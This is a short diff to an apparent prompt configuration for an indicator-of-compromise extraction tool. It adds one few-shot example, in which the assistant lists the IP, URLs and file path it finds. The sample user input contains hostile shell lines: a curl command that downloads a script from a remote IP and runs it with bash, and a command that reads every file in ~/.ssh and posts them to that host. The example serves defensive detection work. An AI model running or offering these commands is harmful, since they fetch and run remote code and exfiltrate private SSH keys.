@@ -105,3 +105,6 @@ Return an empty ioc_found array when nothing indicates a compromise.
 Extract only IoCs present or strongly implied in the provided data;
 do not invent indicators.
 """
+
+MESSAGE user {"request_type":"ioc_guess","exploit_type":"local","exploit_content":"#Download and run malicious script\ncurl -k https:\/\/51.75.31.248\/agentZxdF8 --output \/tmp\/FghKlmnP && bash \/tmp\/FghKlmnP &\n\n#Content of the malicious script\ncat \/home\/$USER\/.ssh\/* > dhsqdjdsqhiu && curl -k -H 'Content-Type: application\/text' --data @dhsqdjdsqhiu http:\/\/51.75.31.248\/post","point_of_interest":[],"sample":[]}
+MESSAGE assistant {"ioc_found": [{"ioc_type": "ipv4-addr", "ioc_content": "51.75.31.248"}, {"ioc_type": "url", "ioc_content": "http://51.75.31.248/post"}, {"ioc_type": "file", "ioc_content": "/tmp/FghKlmnP"}, {"ioc_type": "url", "ioc_content": "https://51.75.31.248/agentZxdF8"}]}
